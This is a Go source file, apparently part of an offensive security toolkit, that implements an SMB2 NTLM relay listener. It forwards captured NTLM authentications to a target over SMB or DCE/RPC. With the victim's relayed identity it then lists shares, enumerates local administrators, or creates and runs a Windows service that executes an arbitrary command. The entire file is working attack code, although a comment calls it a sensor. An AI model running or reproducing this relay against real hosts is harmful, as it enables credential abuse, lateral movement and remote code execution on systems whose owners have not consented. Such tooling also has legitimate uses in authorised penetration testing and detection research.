@@ -1,0 +1,363 @@
+package smb
+
+import (
+	"fmt"
+	"net"
+	"strings"
+	"sync"
+	"time"
+
+	"github.com/TheManticoreProject/Manticore/crypto/spnego"
+	ms_samr "github.com/TheManticoreProject/Manticore/network/dcerpc/ms-protocols/ms-samr"
+	ms_scmr "github.com/TheManticoreProject/Manticore/network/dcerpc/ms-protocols/ms-scmr"
+	mssrvs "github.com/TheManticoreProject/Manticore/network/dcerpc/ms-protocols/ms-srvs"
+	"github.com/TheManticoreProject/Manticore/network/dcerpc/syntax"
+	dcerpcclient "github.com/TheManticoreProject/Manticore/network/dcerpc/v5/client"
+	"github.com/TheManticoreProject/Manticore/network/dcerpc/v5/transport"
+	smb2transport "github.com/TheManticoreProject/Manticore/network/dcerpc/v5/transport/smb2"
+	"github.com/TheManticoreProject/Manticore/network/dcerpc/v5/transport/tcp"
+	smbtransport "github.com/TheManticoreProject/Manticore/network/smb/common/transport"
+	smb2client "github.com/TheManticoreProject/Manticore/network/smb/smb_v20/client"
+	smb2server "github.com/TheManticoreProject/Manticore/network/smb/smb_v20/server"
+	"github.com/TheManticoreProject/Manticore/windows/guid"
+)
+
+// RelayEvent is one relay attempt recorded by the sensor.
+type RelayEvent struct {
+	Timestamp time.Time `json:"timestamp"`
+	Client    string    `json:"client"`
+	Identity  string    `json:"identity"`
+	Action    string    `json:"action"`
+	Result    string    `json:"result"`
+	Error     string    `json:"error,omitempty"`
+}
+
+// RelayOptions configures an SMB2 NTLM relay listener.
+type RelayOptions struct {
+	ListenAddr string
+	TargetHost string
+	TargetPort int
+	Action     string // shares, exec, local-admins
+	Command    string
+	OnEvent    func(RelayEvent)
+	// Transport selects SMB2 session relay (default) or DCE/RPC relay.
+	Transport      string
+	RPCPort        int
+	InterfaceUUID  string
+	InterfaceMajor uint16
+	InterfaceMinor uint16
+	Opnum          uint16
+	Stub           []byte
+}
+
+// Relay is a running SMB2 relay listener.
+type Relay struct {
+	server    *smb2server.Server
+	listener  smbtransport.Listener
+	errCh     chan error
+	done      chan struct{}
+	closeOnce sync.Once
+	statesMu  sync.Mutex
+	states    map[*spnego.AcceptContext]*relayState
+}
+
+// Err reports runtime listener errors.
+func (r *Relay) Err() <-chan error {
+	if r == nil {
+		return nil
+	}
+	return r.errCh
+}
+
+// Close stops the relay listener and closes all tracked outbound targets.
+func (r *Relay) Close() error {
+	if r == nil {
+		return nil
+	}
+	var err error
+	r.closeOnce.Do(func() {
+		close(r.done)
+		if r.server != nil {
+			err = r.server.Close()
+		} else if r.listener != nil {
+			err = r.listener.Close()
+		}
+		r.statesMu.Lock()
+		states := r.states
+		r.states = map[*spnego.AcceptContext]*relayState{}
+		r.statesMu.Unlock()
+		for _, st := range states {
+			closeRelayState(st)
+		}
+	})
+	return err
+}
+
+type relayState struct {
+	mu      sync.Mutex
+	target  *smb2client.Client
+	rpc     *dcerpcclient.Client
+	sid     uint64
+	created time.Time
+}
+
+func closeRelayState(st *relayState) {
+	if st == nil {
+		return
+	}
+	st.mu.Lock()
+	target, rpcTarget := st.target, st.rpc
+	st.target, st.rpc = nil, nil
+	st.mu.Unlock()
+	if target != nil {
+		_ = target.Disconnect()
+	}
+	if rpcTarget != nil {
+		_ = rpcTarget.Close()
+	}
+}
+
+func (r *Relay) dropState(accept *spnego.AcceptContext, state *relayState) {
+	r.statesMu.Lock()
+	if r.states[accept] == state {
+		delete(r.states, accept)
+	}
+	r.statesMu.Unlock()
+	closeRelayState(state)
+}
+
+func (r *Relay) reapIdle(cutoff time.Duration) {
+	ticker := time.NewTicker(15 * time.Second)
+	defer ticker.Stop()
+	for {
+		select {
+		case <-r.done:
+			return
+		case <-ticker.C:
+			now := time.Now()
+			var stale []*relayState
+			r.statesMu.Lock()
+			for accept, st := range r.states {
+				if now.Sub(st.created) > cutoff {
+					delete(r.states, accept)
+					stale = append(stale, st)
+				}
+			}
+			r.statesMu.Unlock()
+			for _, st := range stale {
+				closeRelayState(st)
+			}
+		}
+	}
+}
+
+// StartRelay starts an SMB2 server whose NTLM exchange is relayed to a target.
+func StartRelay(opts RelayOptions) (*Relay, error) {
+	if opts.ListenAddr == "" || opts.TargetHost == "" {
+		return nil, fmt.Errorf("smb: relay listen address and target host are required")
+	}
+	if opts.TargetPort == 0 {
+		opts.TargetPort = 445
+	}
+	if opts.Transport == "" {
+		opts.Transport = "smb"
+	}
+	if opts.Transport != "smb" && opts.Transport != "rpc" {
+		return nil, fmt.Errorf("smb: relay transport must be smb or rpc")
+	}
+	if opts.Transport == "smb" {
+		switch opts.Action {
+		case "shares", "exec", "local-admins":
+		default:
+			return nil, fmt.Errorf("smb: unsupported relay action %q", opts.Action)
+		}
+		if opts.Action == "exec" && strings.TrimSpace(opts.Command) == "" {
+			return nil, fmt.Errorf("smb: relay exec requires a command")
+		}
+	} else {
+		if opts.RPCPort == 0 {
+			opts.RPCPort = 135
+		}
+		if strings.TrimSpace(opts.InterfaceUUID) == "" {
+			return nil, fmt.Errorf("smb: RPC relay requires --uuid")
+		}
+		if _, err := guid.FromFormatD(opts.InterfaceUUID); err != nil {
+			return nil, fmt.Errorf("smb: invalid RPC interface UUID: %w", err)
+		}
+	}
+	targetIP := net.ParseIP(opts.TargetHost)
+	if targetIP == nil {
+		return nil, fmt.Errorf("smb: relay target must be a literal IP")
+	}
+	listener, err := smbtransport.ListenTCP(opts.ListenAddr)
+	if err != nil {
+		return nil, err
+	}
+	relay := &Relay{
+		listener: listener,
+		errCh:    make(chan error, 1),
+		done:     make(chan struct{}),
+		states:   map[*spnego.AcceptContext]*relayState{},
+	}
+	record := func(client, identity, result, errText string) {
+		if opts.OnEvent != nil {
+			opts.OnEvent(RelayEvent{Timestamp: time.Now().UTC(), Client: client, Identity: identity, Action: opts.Action, Result: result, Error: errText})
+		}
+	}
+	srv, err := smb2server.NewServer(smb2server.Config{
+		ServerName: "RELAY", DomainName: "LAB", AllowGuest: false, AllowAnonymous: false,
+		OnAcceptContext: func(accept *spnego.AcceptContext) {
+			state := &relayState{created: time.Now()}
+			relay.statesMu.Lock()
+			relay.states[accept] = state
+			relay.statesMu.Unlock()
+			accept.ChallengeProvider = func(negotiate []byte) ([]byte, error) {
+				framed, err := spnego.CreateNegTokenInit(negotiate)
+				if err != nil {
+					return nil, err
+				}
+				if opts.Transport == "rpc" {
+					g, _ := guid.FromFormatD(opts.InterfaceUUID)
+					sid := syntax.SyntaxID{UUID: *g, MajorVersion: opts.InterfaceMajor, MinorVersion: opts.InterfaceMinor}
+					tr := tcp.New(opts.TargetHost, opts.RPCPort)
+					tr.SetTimeout(10 * time.Second)
+					target := dcerpcclient.NewClient(tr)
+					challenge, err := target.BindRelayNegotiate(sid, framed)
+					if err != nil {
+						relay.dropState(accept, state)
+						return nil, err
+					}
+					state.mu.Lock()
+					old := state.rpc
+					state.rpc = target
+					state.mu.Unlock()
+					if old != nil {
+						_ = old.Close()
+					}
+					return spnego.ExtractNTLMToken(challenge)
+				}
+				target := smb2client.NewClientUsingTCPTransport(targetIP, opts.TargetPort)
+				if err := target.Connect(targetIP, opts.TargetPort); err != nil {
+					relay.dropState(accept, state)
+					return nil, err
+				}
+				challenge, sid, err := target.SessionSetupNegotiateBlob(framed)
+				if err != nil {
+					_ = target.Disconnect()
+					relay.dropState(accept, state)
+					return nil, err
+				}
+				state.mu.Lock()
+				old := state.target
+				state.target, state.sid = target, sid
+				state.mu.Unlock()
+				if old != nil {
+					_ = old.Disconnect()
+				}
+				return spnego.ExtractNTLMToken(challenge)
+			}
+			accept.CredentialLookup = func(domain, username string) ([16]byte, bool) {
+				defer relay.dropState(accept, state)
+				state.mu.Lock()
+				target, rpcTarget, sid := state.target, state.rpc, state.sid
+				state.mu.Unlock()
+				identity := domain + "\\" + username
+				if opts.Transport == "rpc" {
+					if rpcTarget == nil {
+						return [16]byte{}, false
+					}
+					if err := rpcTarget.BindRelayAuthenticate(accept.RawAuthenticateToken); err != nil {
+						record("", identity, "authentication failed", err.Error())
+						return [16]byte{}, false
+					}
+					resp, err := rpcTarget.Call(opts.Opnum, opts.Stub)
+					if err != nil {
+						record("", identity, "RPC call failed", err.Error())
+					} else {
+						record("", identity, fmt.Sprintf("RPC opnum %d returned %d bytes", opts.Opnum, len(resp)), "")
+					}
+					return [16]byte{}, false
+				}
+				if target == nil {
+					return [16]byte{}, false
+				}
+				if err := target.SessionSetupAuthenticateBlob(sid, accept.RawAuthenticateToken); err != nil {
+					record("", identity, "authentication failed", err.Error())
+					return [16]byte{}, false
+				}
+				result, err := performRelayAction(target, opts.Action, opts.Command)
+				if err != nil {
+					record("", identity, "action failed", err.Error())
+				} else {
+					record("", identity, result, "")
+				}
+				return [16]byte{}, false
+			}
+		},
+	})
+	if err != nil {
+		_ = listener.Close()
+		return nil, err
+	}
+	relay.server = srv
+	go func() {
+		if err := srv.Serve(listener); err != nil {
+			select {
+			case relay.errCh <- err:
+			default:
+			}
+		}
+	}()
+	go relay.reapIdle(60 * time.Second)
+	return relay, nil
+}
+
+type relayPipeDialer struct {
+	target *smb2client.Client
+}
+
+func (d relayPipeDialer) RPCTransport(pipe string) (transport.Transport, error) {
+	return smb2transport.New(d.target, pipe), nil
+}
+
+func performRelayAction(target *smb2client.Client, action, command string) (string, error) {
+	switch action {
+	case "shares":
+		if err := target.TreeConnect("IPC$"); err != nil {
+			return "", err
+		}
+		shares, err := mssrvs.New(relayPipeDialer{target}).ListShares()
+		if err != nil {
+			return "", err
+		}
+		return fmt.Sprintf("relayed share enumeration returned %d shares", len(shares)), nil
+	case "local-admins":
+		if err := target.TreeConnect("IPC$"); err != nil {
+			return "", err
+		}
+		sam := ms_samr.New(relayPipeDialer{target})
+		if err := sam.Connect(); err != nil {
+			return "", err
+		}
+		defer sam.Close()
+		sids, err := sam.LocalAliasMembers(544)
+		if err != nil {
+			return "", err
+		}
+		return fmt.Sprintf("relayed local-admins enumeration returned %d SIDs", len(sids)), nil
+	case "exec":
+		if err := target.TreeConnect("IPC$"); err != nil {
+			return "", err
+		}
+		scm := ms_scmr.New(relayPipeDialer{target})
+		if err := scm.Connect(); err != nil {
+			return "", err
+		}
+		defer scm.Close()
+		if err := scm.CreateAndRun("AdioeRelay", command); err != nil {
+			return "", err
+		}
+		return "relayed service execution completed", nil
+	}
+	return "", fmt.Errorf("unsupported relay action")
+}
